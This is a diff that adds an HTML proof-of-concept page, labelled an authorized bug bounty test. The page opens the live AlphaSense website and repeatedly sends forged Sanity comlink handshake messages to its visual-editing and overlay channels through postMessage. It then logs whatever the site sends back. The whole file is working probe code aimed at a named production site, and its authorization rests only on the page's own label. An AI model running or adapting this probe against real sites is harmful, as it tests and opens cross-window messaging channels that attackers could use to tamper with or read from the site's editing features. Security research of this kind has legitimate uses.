@@ -1,0 +1,26 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>AS comlink probe</title>
+<h3>AlphaSense visual-editing comlink probe (authorized bug bounty test)</h3>
+<button id=go>open target</button>
+<pre id=log style="white-space:pre-wrap"></pre>
+<script>
+var L=document.getElementById('log');function log(s){L.textContent+=s+"\n";document.documentElement.setAttribute('data-zqlog',L.textContent.slice(-3000));}
+var w=null,n=0;
+document.getElementById('go').onclick=function(){
+  w=window.open('https://www.alpha-sense.com/','as','width=1000,height=800');
+  log('opened');
+  var iv=setInterval(function(){
+    if(!w){clearInterval(iv);return}
+    n++;
+    var env={domain:"sanity/comlink",connectionId:"c1",channelId:"c1",type:"comlink/handshake/syn",from:"presentation",to:"visual-editing",id:"m"+n,data:{id:"c1",channelId:"c1"}};
+    try{w.postMessage(env,'https://www.alpha-sense.com');}catch(e){log('err '+e)}
+    var env2=JSON.parse(JSON.stringify(env));env2.domain="sanity/channels";env2.to="overlays";env2.type="handshake/syn";
+    try{w.postMessage(env2,'https://www.alpha-sense.com');}catch(e){log('err2 '+e)}
+    if(n>40)clearInterval(iv);
+  },500);
+};
+window.addEventListener('message',function(e){
+  if(e.origin.indexOf('alpha-sense')<0)return;
+  log('FROM '+e.origin+': '+JSON.stringify(e.data).slice(0,400));
+});
+</script>
